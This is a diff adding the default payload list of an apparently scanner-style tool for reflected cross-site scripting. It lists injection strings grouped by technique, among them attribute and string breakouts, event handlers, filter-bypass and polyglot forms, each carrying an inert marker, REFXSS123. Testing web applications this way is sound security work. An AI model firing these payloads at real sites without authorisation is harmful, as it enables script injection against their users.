@@ -1,0 +1,104 @@
+############################################
+# refxss Default Payloads (Reflected XSS)
+# Marker = REFXSS123
+############################################
+
+
+#############################
+# BASIC HTML EXECUTION
+#############################
+
+REFXSS123
+<script>REFXSS123</script>
+<img src=x onerror=REFXSS123>
+<svg onload=REFXSS123>
+<body onload=REFXSS123>
+<iframe src=javascript:REFXSS123>
+
+
+#############################
+# ATTRIBUTE BREAKOUT
+#############################
+
+" autofocus onfocus=REFXSS123 "
+' autofocus onfocus=REFXSS123 '
+"><svg onload=REFXSS123>
+'><img src=x onerror=REFXSS123>
+"><img src=x onerror=REFXSS123>
+'><svg onload=REFXSS123>
+
+
+#############################
+# JAVASCRIPT STRING BREAKOUT
+#############################
+
+";REFXSS123;//
+';REFXSS123;//
+");REFXSS123;//
+');REFXSS123;//
+REFXSS123//
+`REFXSS123`
+
+
+#############################
+# EVENT HANDLER PAYLOADS
+#############################
+
+onmouseover=REFXSS123
+onclick=REFXSS123
+onfocus=REFXSS123
+onpointerenter=REFXSS123
+onmouseenter=REFXSS123
+onanimationstart=REFXSS123
+
+
+#############################
+# SVG + HTML5 TAGS
+#############################
+
+<svg/onload=REFXSS123>
+<details open ontoggle=REFXSS123>
+<marquee onstart=REFXSS123>
+<object data=javascript:REFXSS123>
+<video><source onerror=REFXSS123>
+
+
+#############################
+# FILTER BYPASS STYLE
+#############################
+
+<img/src=x/onerror=REFXSS123>
+<svg><script>REFXSS123</script>
+<svg><desc><![CDATA[REFXSS123]]></desc>
+<math href=javascript:REFXSS123>
+
+
+#############################
+# POLYGLOT STYLE
+#############################
+
+jaVasCript:REFXSS123
+</script><script>REFXSS123</script>
+--><svg onload=REFXSS123>
+"><script>REFXSS123</script>
+'><script>REFXSS123</script>
+
+
+#############################
+# COMMENT BREAKOUT
+#############################
+
+--><script>REFXSS123</script>
+*/REFXSS123/*
+<!--REFXSS123-->
+
+
+#############################
+# EDGE CASES
+#############################
+
+javascript:REFXSS123
+data:text/html,<script>REFXSS123</script>
+REFXSS123#
+REFXSS123//
+
